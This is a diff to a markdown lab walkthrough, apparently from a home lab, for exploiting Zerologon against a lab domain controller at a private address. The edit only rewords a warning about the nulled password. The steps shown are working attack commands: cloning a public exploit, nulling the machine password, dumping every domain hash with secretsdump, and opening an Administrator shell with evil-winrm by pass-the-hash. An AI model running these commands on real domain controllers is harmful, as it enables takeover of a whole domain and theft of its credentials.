@@ -21,7 +21,7 @@ With the domain controller running we will launch everything from the kali box.
 * Start by scanning the network with nmap to find the domain controller, I saved mine to a file and utilized the address: ` nmap -sV -sC -oA scan/initial 192.168.194.128
  `
 * Clone this script designed by Sq00ky from TryHackMe, this contains the actual exploit: `git clone https://github.com/Sq00ky/Zero-Logon-Exploit.git `
-💡 This is the point of no return, the script will create a null password which will expose the domain controller. The password will need to be replaced post exploit or the domain controller may not function properly.
+💡 This is the point of no return, the script will create a null password which will expose the domain controller. The domain controller may not function properly. Save a snapshot of the DC.
 * Run the script using the hostname of the domain controller and it's IP address: ` python3 zeroLogon-NullPass.py AD01 192.168.194.128 ` 
 * Run this script from Impacket to view all of the accounts and hashes: ` secretsdump.py -just-dc -no-pass AD01\$@192.168.194.128 `
 * Launch a shell to the administrators account without a password using their hash: ` evil-wimrm -u Administrator -H cc1e04fc11a158d2196a7e9efa7a7069 -i 192.168.194.128 `
